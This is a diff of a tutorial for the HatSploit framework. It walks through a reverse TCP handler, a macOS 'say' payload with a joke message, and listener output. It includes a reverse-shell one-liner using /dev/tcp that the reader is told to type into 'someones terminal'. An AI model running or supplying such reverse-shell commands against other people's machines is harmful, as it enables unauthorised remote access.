@@ -93,34 +93,14 @@ First, we need to configure HatSploit to handle tcp connections, for this, we wi
 [*] Using default payload unix/generic/bash_reverse_tcp...
 (hsf: exploit: Reverse TCP Handler)> set payload macos/x64/say
 [i] PAYLOAD ==> macos/x64/say
-(hsf: exploit: Reverse TCP Handler)> show options
- 
-Module Options (exploit/unix/handler/reverse_tcp):
- 
-    Option     Value                            Required    Description                 
-    ------     -----                            --------    -----------                 
-    BLINDER    no                               yes         Use Blinder.                
-    LHOST      0.0.0.0                          yes         Local host to listen on.    
-    LPORT      8888                             yes         Local port to listen on.    
-    PAYLOAD    unix/generic/bash_reverse_tcp    yes         Payload to use.             
-    SRVHOST    0.0.0.0                          yes         Local host to listen on.    
-    SRVPORT    8888                             yes         Local port to listen on.
- 
- 
-Payload Options (macos/x64/say):
- 
-    Option     Value             Required    Description        
-    ------     -----             --------    -----------        
-    MESSAGE    Hello, Friend!    yes         Message to say.    
- 
 (hsf: exploit: Reverse TCP Handler)>
 ```
 
 Payload configured to say `Hello, Friend!`, so let's change it to something more fun.
 
 ```
-(hsf: exploit: Reverse TCP Handler)> set message 'Look behind yourself'
-[i] MESSAGE ==> Look behind yourself
+(hsf: exploit: Reverse TCP Handler)> set message 'Stalin Vodka Balalayka'
+[i] MESSAGE ==> Stalin Vodka Balalayka
 (hsf: exploit: Reverse TCP Handler)>
 ```
 
@@ -130,15 +110,15 @@ Pretty funny, isn't it? Now, let's start our module in the background `run -j`.
 (hsf: exploit: Reverse TCP Handler)> run -j
 [*] Running module as a background job...
 [i] Module started as a background job 0.
-[*] Listening on port 8888...
+ 
+[*] Starting TCP listener on port 8888...
 ```
 
 Now open someones terminal and type something like this - `/bin/sh &>/dev/tcp/<ip>/8888 0>&1` to send tcp request.
 
 ```
-[*] Connecting to 192.168.2.110...   
-[*] Establishing connection...       
-[*] Sending payload stage...
-[*] Executing payload...
-[!] Payload completed but no session was opened.
+[*] Establishing connection (127.0.0.1:50778 -> 0.0.0.0:8888)...
+[*] Sending payload stage (8568 bytes)...
+[!] Payload sent but no session was opened.
+[+] Exploit module completed!
 ```
